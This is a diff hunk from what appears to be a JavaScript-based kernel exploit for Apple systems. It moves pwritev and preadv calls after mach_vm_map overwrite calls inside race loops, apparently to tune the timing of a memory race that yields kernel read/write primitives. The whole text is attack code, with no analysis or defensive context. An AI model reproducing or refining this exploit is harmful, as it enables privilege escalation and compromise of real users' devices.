@@ -711,13 +711,13 @@
     let w = 0n;
     for (let try_idx = 0n; try_idx < highiest_success_idx + 100n; try_idx++) {
       uwrite64(race_sync_ptr, 1n);
-      w = pwritev(read_fd, iov, 1n, 0x3f00n);
       cmp8_wait_for_change(race_sync_ptr, 1);
       kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
       if (kr != KERN_SUCCESS) {
         LOG("[-] mach_vm_map failed!!!");
         exit(0n);
       }
+      w = pwritev(read_fd, iov, 1n, 0x3f00n);
       if (w == 0xFFFFFFFFFFFFFFFFn) {
         let r = pread(read_fd, buffer, size, 0x3f00n + offset);
         let marker = uread64(buffer);
@@ -758,13 +758,13 @@
     pwrite(write_fd, buffer, size, 0x3f00n + offset);
     for (let try_idx = 0n; try_idx < 20n; try_idx++) {
       uwrite64(race_sync_ptr, 1n);
-      preadv(write_fd, iov, 1n, 0x3f00n);
       cmp8_wait_for_change(race_sync_ptr, 1);
       kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
       if (kr != KERN_SUCCESS) {
         LOG("[-] mach_vm_map failed!!!");
         exit(0n);
       }
+      preadv(write_fd, iov, 1n, 0x3f00n);
     }
     uwrite64(target_object_sync_ptr, 0n);
     return;
